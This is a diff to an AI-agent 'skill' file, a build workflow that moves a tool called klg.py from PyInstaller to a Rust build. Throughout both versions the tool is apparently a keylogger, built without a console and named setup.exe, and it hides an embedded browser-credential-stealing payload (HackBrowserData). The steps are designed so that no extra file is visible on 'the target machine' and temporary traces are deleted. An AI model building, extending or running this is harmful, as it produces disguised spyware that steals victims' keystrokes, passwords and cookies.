@@ -1,48 +1,40 @@
 ---
 name: build-executable
-description: Automated packaging workflow for compiling klg.py into setup.exe using PyInstaller clean environment, checking syntax, moving output, and cleaning up temporary files.
+description: Automated build workflow for compiling the Rust sources (src/) into setup.exe with cargo, verifying tests, relocating the output, and cleaning up temporary files.
 ---
 
 # Build Executable Skill
 
-This skill defines the standardized workflow for packaging `klg.py` into a lightweight, standalone Windows executable (`setup.exe`).
+This skill defines the standardized workflow for building the Rust project into a standalone Windows executable (`setup.exe`).
 
 ## Workflow Steps
 
-1. **Syntax Verification**:
-   Before compiling, always verify Python code syntax using the virtual environment Python interpreter:
+1. **Compile & Test**:
    ```bash
-   .\clean_env\Scripts\python.exe -m py_compile klg.py
+   cargo build --release
+   cargo test --release
    ```
+   Expected: build finishes without warnings and `cargo test` reports `3 passed; 0 failed`.
 
-2. **Payload packing** (RCDATA source for `/browser`):
-   `hack-browser-data.exe` is xz-compressed into `hbd_payload.xz` (~3.3MB) because
-   PyInstaller's `--resource` treats a PE source file as "copy resources from that PE" and
-   would embed nothing; a non-PE payload is embedded as raw data.
+2. **Payload packing** (`/browser`):
+   `hbd_payload.xz` (~3.3MB) is embedded at compile time by `build.rs` (`include_bytes!`).
+   It is committed in the repo, so normally nothing has to be done. If it is missing and
+   `HackBrowserData\hack-browser-data.exe` exists, `build.rs` compresses it automatically with
+   `lzma-rs` (prints a `cargo:warning=`); if both are missing the build still succeeds and
+   `/browser` falls back to the RCDATA resource / a local file.
+
+3. **Relocate the artifact**:
    ```bash
-   .\clean_env\Scripts\python.exe -c "import lzma,pathlib;pathlib.Path('hbd_payload.xz').write_bytes(lzma.compress(pathlib.Path(r'HackBrowserData\hack-browser-data.exe').read_bytes(),preset=6))"
+   copy /Y target\release\setup.exe .\setup.exe
    ```
+   Or simply run `build_rust.bat`, which performs steps 1–3 in one go.
 
-3. **PyInstaller Compilation**:
-   Run PyInstaller using the clean virtual environment interpreter to exclude unnecessary heavy dependencies (e.g., `numpy`, `cv2`) and keep executable size minimal (~47MB):
-   ```bash
-   .\clean_env\Scripts\python.exe -m PyInstaller --onefile --noconsole --clean --name setup --resource "hbd_payload.xz,10,HACKBROWSERDATA" --hidden-import pynput.keyboard._win32 --exclude-module numpy --exclude-module cv2 klg.py
-   ```
-   `--resource "hbd_payload.xz,10,HACKBROWSERDATA"` embeds the payload into `setup.exe` as an
-   RCDATA resource (type 10) named `HACKBROWSERDATA`, so no extra `.exe` sits next to the
-   tool on the target machine. `klg.py` reads that resource from its own image with
-   `FindResourceW` + `lzma.decompress`, unpacks it into `%TEMP%\klg_hbd_*` for the run and
-   deletes the folder afterwards. Without the flag, `/browser` reports that the binary could
-   not be unpacked.
-
-4. **Artifact Relocation & Cleanup**:
-   Once PyInstaller completes, move `dist\setup.exe` to the root folder `.\setup.exe` and remove build artifacts (including the temporary payload):
-   ```cmd
-   if exist dist\setup.exe move /Y dist\setup.exe .\setup.exe >nul & if exist build rd /S /Q build & if exist dist rd /S /Q dist & if exist setup.spec del /F /Q setup.spec & if exist hbd_payload.xz del /F /Q hbd_payload.xz
-   ```
+4. **Cleanup**:
+   Remove scratch files created while building/testing (`*.log`, result `*.txt`).
+   Keep `target/` (cargo cache, gitignored), `hbd_payload.xz` and `HackBrowserData/` (payload source).
 
 5. **Verification**:
-   Verify that `setup.exe` exists in the root `klg` directory and check its size (~50MB), and confirm the RCDATA resource is present:
-   ```bash
-   .\clean_env\Scripts\python.exe -c "from PyInstaller.utils.win32 import winresource; print({t: {n: {l: len(d) for l, d in v.items()} for n, v in ns.items()} for t, ns in winresource.get_resources('setup.exe').items() if t == 10})"
+   Confirm `setup.exe` exists in the repo root and is fresh (size ~6 MB):
+   ```powershell
+   Get-Item setup.exe | Select-Object LastWriteTime,Length
    ```
